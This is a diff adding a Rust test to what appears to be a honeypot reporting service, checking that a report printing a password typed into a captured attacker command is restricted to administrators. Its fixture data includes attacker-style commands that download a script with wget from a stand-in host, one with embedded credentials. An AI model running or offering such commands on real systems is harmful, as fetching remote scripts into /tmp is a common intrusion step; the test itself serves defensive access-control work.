@@ -1150,6 +1150,36 @@ async fn a_viewer_s_report_lists_hold_only_what_the_viewer_can_open() {
     }
 }
 
+/// The same for a password somebody typed, where the report prints it.
+#[test]
+fn a_report_that_prints_a_typed_password_is_for_administrators() {
+    // The router's set-up and the rendering need more stack than a test thread has in a debug build.
+    let run = || tokio::runtime::Builder::new_current_thread().enable_all().build().unwrap().block_on(report_for_administrators());
+    std::thread::Builder::new().stack_size(16 << 20).spawn(run).unwrap().join().unwrap();
+}
+
+async fn report_for_administrators() {
+    async fn made(command: &str, elements: &[&str]) -> bool {
+        let record = json!({"_id": "e1", "_index": "i", "_source": {"@timestamp": "2026-12-01T00:00:00Z", "event": {"sensor": "cowrie"}, "source": {"ip": "192.0.2.1"},
+            "honeypot": {"canonical_command": command, "event": "cowrie.command.input"}}});
+        let answer = json!({"_shards": {"total": 1, "successful": 1, "failed": 0}, "hits": {"total": {"value": 1, "relation": "eq"}, "hits": [record]}, "found": false, "result": "created"});
+        let store = Router::new().fallback(move || {
+            let answer = answer.clone();
+            async move { axum::Json(answer) }
+        });
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.expect("bind stub");
+        let url = format!("http://{}", listener.local_addr().expect("stub addr"));
+        tokio::spawn(async move { axum::serve(listener, store).await.ok() });
+        let walk = Walk::over(url, Asked::default());
+        let definition = serde_json::from_value(json!({"id": "d", "name": "weekly", "template": "security", "theme": "dark", "elements": elements})).unwrap();
+        crate::reports_api::render_definition_to_stored(&walk.state, &definition, "manual", None).await.expect("renders").viewer_readable
+    }
+    let rows = [crate::report_pdf::ELEMENT_COVER, crate::report_pdf::ELEMENT_EVENT_APPENDIX];
+    assert!(made("cd /tmp; wget http://192.0.2.9/x.sh", &rows).await);
+    assert!(!made("cd /tmp; wget http://u1:P7x9Kq@h1.example/x.sh", &rows).await);
+    assert!(made("cd /tmp; wget http://u1:P7x9Kq@h1.example/x.sh", &rows[..1]).await, "no row is printed");
+}
+
 /// Every form a recording is handed out in, the frames read one after another.
 #[tokio::test]
 async fn a_viewer_s_recording_names_no_token() {
